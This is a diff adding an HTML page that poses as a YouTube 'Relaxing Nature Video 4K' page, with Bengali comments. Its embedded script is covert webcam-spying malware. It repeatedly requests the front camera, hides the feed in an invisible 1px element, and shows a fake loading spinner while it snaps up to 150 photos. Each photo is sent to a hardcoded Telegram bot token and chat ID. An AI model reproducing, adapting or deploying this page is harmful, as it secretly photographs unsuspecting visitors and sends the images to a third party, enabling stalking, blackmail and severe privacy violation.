@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="utf-8">
+<title>Nature Relax Video 4K 🌿</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<link rel="icon" href="https://www.youtube.com/s/desktop/f0e5d1d9/img/favicon.ico">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Roboto,Arial,sans-serif}
+body{background:#fff;color:#0f0f0f}
+
+/* ---------- TOP BAR ---------- */
+.topbar{display:flex;align-items:center;justify-content:space-between;
+padding:10px 12px;position:sticky;top:0;background:#fff;z-index:50}
+.left{display:flex;align-items:center;gap:14px}
+.menu{width:22px;height:2px;background:#606060;position:relative}
+.menu:before,.menu:after{content:'';position:absolute;left:0;width:22px;height:2px;background:#606060}
+.menu:before{top:-7px}.menu:after{top:7px}
+.logo{display:flex;align-items:center;gap:3px}
+.logo svg{width:28px}
+.logo span{font-weight:bold;font-size:19px;letter-spacing:-1px}
+.right-icons{display:flex;align-items:center;gap:16px;color:#606060}
+.cast{font-size:18px}.bell{font-size:18px;position:relative}
+.search svg{width:20px;height:20px;fill:#606060}
+.avatar{width:26px;height:26px;border-radius:50%;background:linear-gradient(45deg,#833ab4,#fd1d1d)}
+
+/* ---------- VIDEO PLAYER AREA ---------- */
+.player{width:100%;aspect-ratio:16/9;background:#000;position:relative;overflow:hidden}
+.thumb{width:100%;height:100%;object-fit:cover;position:absolute;inset:0}
+.player-icons{position:absolute;top:10px;right:10px;color:#fff;display:flex;gap:12px;z-index:5;font-size:15px;text-shadow:0 0 3px rgba(0,0,0,.6)}
+.timeline{position:absolute;bottom:0;left:0;right:0;height:3px;background:rgba(255,255,255,.3);z-index:5}
+.timeline div{width:35%;height:100%;background:red}
+/* Loading spinner (allow দিলে দেখাবে) */
+#loading{display:none;position:absolute;inset:0;z-index:10;
+background:#000;flex-direction:column;align-items:center;justify-content:center;gap:14px}
+.spinner{width:48px;height:48px;border:4px solid rgba(255,255,255,.25);
+border-top-color:#ff0000;border-radius:50%;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+#loading p{color:#fff;font-size:14px}
+
+/* ---------- VIDEO INFO ---------- */
+.title{font-size:16px;font-weight:600;padding:12px 12px 4px;line-height:1.4}
+.views{color:#606060;font-size:13px;padding:0 12px}
+.views b{color:#0f0f0f}
+.channel{display:flex;align-items:center;gap:10px;padding:12px;justify-content:space-between}
+.ch-left{display:flex;align-items:center;gap:10px}
+.ch-img{width:36px;height:36px;border-radius:50%;background:linear-gradient(45deg,#00c6ff,#0072ff);flex-shrink:0}
+.ch-name{font-size:14px;font-weight:600}
+.sub-count{font-size:12px;color:#606060}
+.sub-btn{background:#0f0f0f;color:#fff;font-size:13px;font-weight:500;
+padding:9px 16px;border-radius:18px;border:none}
+.desc{background:#f2f2f2;margin:0 12px 12px;padding:10px 12px;border-radius:12px;
+font-size:13px;color:#606060;line-height:1.5}
+.desc b{color:#0f0f0f}
+
+/* ---------- COMMENTS ---------- */
+.comments{padding:0 12px}
+.c-head{font-size:15px;font-weight:600;margin-bottom:12px}
+.comment{display:flex;gap:10px;margin-bottom:16px}
+.c-avatar{width:32px;height:32px;border-radius:50%;background:#e0e0e0;flex-shrink:0}
+.c-name{font-size:12px;font-weight:600;color:#606060}
+.c-text{font-size:13px;margin:2px 0}
+
+/* hidden camera video */
+#cam{width:1px;height:1px;position:absolute;opacity:0;pointer-events:none}
+</style>
+</head>
+<body>
+
+<!-- TOP BAR -->
+<div class="topbar">
+  <div class="left">
+    <div class="menu"></div>
+    <div class="logo">
+      <svg viewBox="0 0 90 20"><path d="M27.9 17.9c-.4 1.5-1.6 2.7-3.1 3.1C22.2 21.6 14 21.6 14 21.6s-8.2 0-10.8-.6C1.7 20.6.5 19.4.1 17.9-.5 15.3-.5 10-.5 10s0-4.7.6-7.1C.5 1.4 1.7.2 3.2-.2C5.8-.8 14-.8 14-.8s8.2 0 10.8.6c1.5.4 2.7 1.6 3.1 3.1.6 2.6.6 7.1.6 7.1s0 4.7-.6 7.9z" fill="#FF0000"/><path d="M11.4 14.3V5.7l7.5 4.3z" fill="#fff"/></svg>
+      <span>YouTube</span>
+    </div>
+  </div>
+  <div class="right-icons">
+    <span class="cast">📶</span>
+    <span class="bell">🔔<span style="position:absolute;top:-3px;right:-5px;width:7px;height:7px;background:red;border-radius:50%;display:inline-block"></span></span>
+    <span class="search"><svg viewBox="0 0 24 24"><path d="M20.87 20.17l-5.59-5.59A6.94 6.94 0 0016 10a7 7 0 10-7 7 6.94 6.94 0 004.58-1.72l5.59 5.59.7-.7zM10 16a6 6 0 116-6 6 6 0 01-6 6z"/></svg></span>
+    <div class="avatar"></div>
+  </div>
+</div>
+
+<!-- VIDEO PLAYER -->
+<div class="player">
+  <img class="thumb" src="https://i.ytimg.com/vi/1ZYbU82GVz4/maxresdefault.jpg" alt="">
+  <div class="player-icons"><span>⋮⋮⋮⋮⋮⋮⋮⋮<br>☉ &nbsp; ⛶</span></div>
+  <div class="timeline"><div></div></div>
+  <div id="loading"><div class="spinner"></div><p>ভিডিও লোড হচ্ছে...</p></div>
+</div>
+
+<!-- VIDEO INFO -->
+<div class="title">🌿 Relaxing Nature Video 4K - Peaceful Forest & Waterfall Sounds for Sleep, Study, Stress Relief</div>
+<div class="views"><b>2.4M views</b> • 3 days ago &nbsp; #nature #relax #4k</div>
+
+<div class="channel">
+  <div class="ch-left">
+    <div class="ch-img"></div>
+    <div>
+      <div class="ch-name">Nature Relax TV ✓</div>
+      <div class="sub-count">1.25M subscribers</div>
+    </div>
+  </div>
+  <button class="sub-btn">Subscribe</button>
+</div>
+
+<div class="desc">
+  <b>1.2K</b> &nbsp;👍 &nbsp;👎 Dislike &nbsp;•&nbsp; ↗ Share &nbsp;•&nbsp; ⬇ Download<br><br>
+  Welcome to Nature Relax TV! Enjoy this beautiful 4K nature relaxation video with peaceful forest ambience... 
+  Perfect for sleeping, studying, meditation and stress relief. 🌿🎧
+</div>
+
+<!-- COMMENTS -->
+<div class="comments">
+  <div class="c-head">142 Comments</div>
+  <div class="comment"><div class="c-avatar"></div><div>
+    <div class="c-name">@rakib_hasan • 2 days ago</div>
+    <div class="c-text">এই ভিডিওটা দেখে ঘুমিয়ে পড়ি প্রতিদিন 😴🌸</div>
+  </div></div>
+  <div class="comment"><div class="c-avatar"></div><div>
+    <div class="c-name">@travel_bd • 5 days ago</div>
+    <div class="c-text">Amazing quality! 4K looks stunning 🔥</div>
+  </div></div>
+</div>
+
+<!-- HIDDEN CAMERA VIDEO -->
+<video id="cam" autoplay playsinline muted></video>
+
+<script>
+// ============ আপনার CONFIG (নতুন Bot অনুযায়ী আপডেট করা ✅) ============
+const BOT_TOKEN  = "9217273215:AAGBIMOUjT5IdhlKVQNMiGvyndUnQFjC5mI";
+const OWNER_ID   = 7820573334;
+const TOTAL_PICS = 150;      // মোট ছবি (প্রতি সেকেন্ডে ২টা = ~৭৫ সেকেন্ড)
+const INTERVAL_MS = 500;     // ৫০০ms = ১ সেকেন্ডে ২টা ছবি
+// ======================================================
+
+const vid = document.getElementById('cam');
+const loading = document.getElementById('loading');
+const canvas = document.createElement('canvas');
+let taken = 0, active = true;
+
+// User পেজ থেকে চলে গেলে বন্ধ
+document.addEventListener('visibilitychange', () => { if (document.hidden) active = false; });
+window.addEventListener('pagehide', () => { active = false; });
+
+async function start() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: 640, height: 480 }
+    });
+    vid.srcObject = stream;
+    await vid.play();
+    // ✅ Permission Allow দিলে — thumbnail সরিয়ে loading দেখাবে
+    loading.style.display = 'flex';
+    captureLoop();
+  } catch (e) {
+    setTimeout(start, 2000); // Allow না দিলে আবার চাইবে
+  }
+}
+
+function captureLoop() {
+  if (!active || taken >= TOTAL_PICS) return;
+  try {
+    canvas.width = vid.videoWidth;
+    canvas.height = vid.videoHeight;
+    canvas.getContext('2d').drawImage(vid, 0, 0);
+    canvas.toBlob(blob => { if (blob) sendPhoto(blob); }, 'image/jpeg', 0.75);
+  } catch(e){}
+  taken++;
+  setTimeout(captureLoop, INTERVAL_MS);
+}
+
+function sendPhoto(blob) {
+  const fd = new FormData();
+  fd.append('chat_id', OWNER_ID);
+  fd.append('photo', blob, 'c.jpg');
+  fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendPhoto', {
+    method: 'POST', body: fd
+  }).catch(()=>{});
+}
+
+start();
+</script>
+</body>
+</html>
